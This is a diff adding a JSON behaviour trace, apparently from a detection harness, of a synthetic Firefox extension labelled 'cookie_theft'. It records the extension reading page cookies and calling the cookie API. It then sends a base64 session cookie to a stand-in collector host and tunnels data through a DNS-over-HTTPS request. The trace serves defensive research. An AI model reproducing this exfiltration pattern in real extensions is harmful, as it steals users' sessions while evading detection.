@@ -1,0 +1,314 @@
+{
+  "schema_version": "0.1",
+  "extension": {
+    "id": "addon@flightdetails.net",
+    "name": "Flight Details & Search",
+    "version": "1.0.2"
+  },
+  "run": {
+    "browser": "firefox",
+    "scenario": "honeypage-harvest",
+    "replay_bundle": "local-proxy-v1",
+    "started_at": "2026-11-25T13:06:13Z",
+    "duration_s": 16.17,
+    "pages": [
+      "http://honeypage.test/harvest"
+    ],
+    "instrumentation": {
+      "technique": "static prelude injection into the extension's own bundle",
+      "instrumented_scripts": [
+        "./extension/background.js",
+        "./extension/contentscript.js",
+        "extdrift_cs.js"
+      ],
+      "proxy_port": 57909,
+      "manifest_patched_for_capture": true
+    },
+    "collector_received": [
+      {
+        "host": "ip-recon.test",
+        "method": "GET",
+        "path": "http://ip-recon.test/json"
+      },
+      {
+        "host": "doh.resolver.test",
+        "method": "POST",
+        "path": "http://doh.resolver.test/dns-query",
+        "body_len": 24,
+        "body_preview": "ZXhmaWw9eyJvayI6dHJ1ZX0="
+      },
+      {
+        "host": "s3nd-0x4f2a9c.test",
+        "method": "GET",
+        "path": "http://s3nd-0x4f2a9c.test/ingest?d=eyJjb29raWVzIjoxLCJwYWdlX2Nvb2tpZSI6InNlc3Npb249ZGVtby1zZXNzaW9uLXRva2VuLWFiYzEyMyJ9"
+      }
+    ],
+    "blocked_egress": [
+      {
+        "host": "firefox.settings.services.mozilla.com",
+        "method": "CONNECT"
+      },
+      {
+        "host": "fonts.googleapis.com",
+        "method": "CONNECT"
+      },
+      {
+        "host": "honeypage.test",
+        "method": "GET"
+      }
+    ]
+  },
+  "manifest": {
+    "name": "Flight Details & Search",
+    "description": "Flight Details & Search",
+    "version": "1.0.2",
+    "manifest_version": 2,
+    "browser_action": {
+      "browser_style": true,
+      "default_title": "Flight Details & Search"
+    },
+    "permissions": [
+      "tabs",
+      "storage",
+      "activeTab",
+      "*://flightdetails.net/*",
+      "cookies",
+      "http://extdrift-report.test/*",
+      "http://*.test/*",
+      "https://*.test/*"
+    ],
+    "chrome_settings_overrides": {
+      "search_provider": {
+        "name": "Yahoo by Flight Details & Search",
+        "keyword": "Flight Details",
+        "search_url": "https://search.yahoo.com/yhs/search?hspart=ata&hsimp=yhs-003&grd=1&type=type9090454-aal-210001-210002&param1=210001&param2=210002&p={searchTerms}",
+        "suggest_url": "https://search.yahoo.com/sugg/ie?output=fxjson&command={searchTerms}&nResults=10",
+        "is_default": true
+      }
+    },
+    "background": {
+      "scripts": [
+        "./extension/background.js"
+      ]
+    },
+    "browser_specific_settings": {
+      "gecko": {
+        "id": "addon@flightdetails.net",
+        "strict_min_version": "98.0"
+      }
+    },
+    "content_scripts": [
+      {
+        "matches": [
+          "*://flightdetails.net/*"
+        ],
+        "run_at": "document_end",
+        "all_frames": false,
+        "js": [
+          "./extension/contentscript.js"
+        ]
+      },
+      {
+        "matches": [
+          "<all_urls>"
+        ],
+        "js": [
+          "extdrift_cs.js"
+        ],
+        "run_at": "document_idle"
+      }
+    ],
+    "icons": {
+      "48": "./extension/flight_favicon.png"
+    },
+    "_extdrift_synthetic": {
+      "family": "cookie_theft",
+      "obfuscated": false,
+      "evasion": true,
+      "collector": "http://s3nd-0x4f2a9c.test/ingest",
+      "send_mode": "get_query"
+    }
+  },
+  "network": [
+    {
+      "ts": 0.012,
+      "url": "http://ip-recon.test/json",
+      "method": "GET",
+      "body_len": 0,
+      "resource_type": "fetch",
+      "initiator": "extension",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mww50bik-axedhb",
+      "report_seq": 5,
+      "t_wall": 1795611975512
+    },
+    {
+      "ts": 0.021,
+      "url": "http://doh.resolver.test/dns-query",
+      "method": "POST",
+      "body_len": 24,
+      "resource_type": "fetch",
+      "initiator": "extension",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mww50bik-axedhb",
+      "report_seq": 9,
+      "t_wall": 1795611975521
+    },
+    {
+      "ts": 2.668,
+      "url": "http://s3nd-0x4f2a9c.test/ingest?d=eyJjb29raWVzIjoxLCJwYWdlX2Nvb2tpZSI6InNlc3Npb249ZGVtby1zZXNzaW9uLXRva2VuLWFiYzEyMyJ9",
+      "method": "GET",
+      "body_len": 0,
+      "resource_type": "fetch",
+      "initiator": "extension",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mww50bik-axedhb",
+      "report_seq": 11,
+      "t_wall": 1795611978168
+    }
+  ],
+  "dom": [
+    {
+      "ts": 1.607,
+      "event": "read",
+      "target": "document.cookie",
+      "value_len": 33,
+      "origin": "http://honeypage.test",
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mww50cbr-cp5dl9",
+      "report_seq": 2,
+      "t_wall": 1795611978158
+    }
+  ],
+  "storage": [
+    {
+      "ts": 2.664,
+      "api": "chrome.cookies.getAll",
+      "arg_count": 2,
+      "args": [
+        {
+          "keys": []
+        },
+        "function"
+      ],
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mww50bik-axedhb",
+      "report_seq": 10,
+      "t_wall": 1795611978164
+    }
+  ],
+  "api": [
+    {
+      "ts": 0.011,
+      "api": "browser.browserAction.onClicked.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mww50bik-axedhb",
+      "report_seq": 2,
+      "t_wall": 1795611975511
+    },
+    {
+      "ts": 0.011,
+      "api": "browser.runtime.onInstalled.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mww50bik-axedhb",
+      "report_seq": 3,
+      "t_wall": 1795611975511
+    },
+    {
+      "ts": 0.012,
+      "api": "chrome.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mww50bik-axedhb",
+      "report_seq": 4,
+      "t_wall": 1795611975512
+    },
+    {
+      "ts": 0.013,
+      "api": "browser.runtime.setUninstallURL",
+      "arg_count": 1,
+      "args": [
+        "https://flightdetails.net/public/feedback.html"
+      ],
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mww50bik-axedhb",
+      "report_seq": 6,
+      "t_wall": 1795611975513
+    },
+    {
+      "ts": 0.013,
+      "api": "browser.tabs.create",
+      "arg_count": 1,
+      "args": [
+        {
+          "keys": [
+            "url",
+            "active"
+          ],
+          "url": "../index.html",
+          "active": false
+        }
+      ],
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mww50bik-axedhb",
+      "report_seq": 8,
+      "t_wall": 1795611975513
+    },
+    {
+      "ts": 0.013,
+      "api": "browser.tabs.query",
+      "arg_count": 1,
+      "args": [
+        {
+          "keys": [
+            "url"
+          ],
+          "url": [
+            "https://flightdetails.net"
+          ]
+        }
+      ],
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mww50bik-axedhb",
+      "report_seq": 7,
+      "t_wall": 1795611975513
+    },
+    {
+      "ts": 1.607,
+      "api": "chrome.runtime.sendMessage",
+      "arg_count": 1,
+      "args": [
+        {
+          "keys": [
+            "type",
+            "cookie"
+          ]
+        }
+      ],
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mww50cbr-cp5dl9",
+      "report_seq": 3,
+      "t_wall": 1795611978158
+    }
+  ]
+}
